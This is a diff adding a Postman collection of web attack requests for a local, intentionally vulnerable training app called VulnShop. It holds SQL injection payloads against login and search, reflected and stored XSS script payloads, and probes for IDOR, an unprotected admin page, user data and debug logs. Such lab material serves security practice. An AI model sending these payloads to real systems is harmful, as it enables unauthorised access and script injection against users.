@@ -1,0 +1,105 @@
+{
+  "info": {
+    "name": "VulnShop Pentest Collection",
+    "description": "Postman collection for exercising the intentionally vulnerable VulnShop local lab.",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "variable": [
+    {
+      "key": "baseUrl",
+      "value": "http://localhost:3000"
+    }
+  ],
+  "item": [
+    {
+      "name": "Login SQL Injection",
+      "request": {
+        "method": "POST",
+        "header": [
+          {
+            "key": "Content-Type",
+            "value": "application/x-www-form-urlencoded"
+          }
+        ],
+        "body": {
+          "mode": "urlencoded",
+          "urlencoded": [
+            {
+              "key": "username",
+              "value": "' OR 1=1 -- "
+            },
+            {
+              "key": "password",
+              "value": "anything"
+            }
+          ]
+        },
+        "url": "{{baseUrl}}/login"
+      }
+    },
+    {
+      "name": "Search SQL Injection",
+      "request": {
+        "method": "GET",
+        "url": "{{baseUrl}}/products?q=' OR 1=1 -- "
+      }
+    },
+    {
+      "name": "Reflected XSS",
+      "request": {
+        "method": "GET",
+        "url": "{{baseUrl}}/products?q=<script>alert('reflected')</script>"
+      }
+    },
+    {
+      "name": "Stored XSS Review",
+      "request": {
+        "method": "POST",
+        "header": [
+          {
+            "key": "Content-Type",
+            "value": "application/x-www-form-urlencoded"
+          }
+        ],
+        "body": {
+          "mode": "urlencoded",
+          "urlencoded": [
+            {
+              "key": "comment",
+              "value": "<script>alert('stored')</script>"
+            }
+          ]
+        },
+        "url": "{{baseUrl}}/products/1/reviews"
+      }
+    },
+    {
+      "name": "IDOR Orders",
+      "request": {
+        "method": "GET",
+        "url": "{{baseUrl}}/orders/3"
+      }
+    },
+    {
+      "name": "Broken Access Control Admin",
+      "request": {
+        "method": "GET",
+        "url": "{{baseUrl}}/admin"
+      }
+    },
+    {
+      "name": "Sensitive Data API",
+      "request": {
+        "method": "GET",
+        "url": "{{baseUrl}}/api/users/1"
+      }
+    },
+    {
+      "name": "Debug Logs Exposure",
+      "request": {
+        "method": "GET",
+        "url": "{{baseUrl}}/debug/logs"
+      }
+    }
+  ]
+}
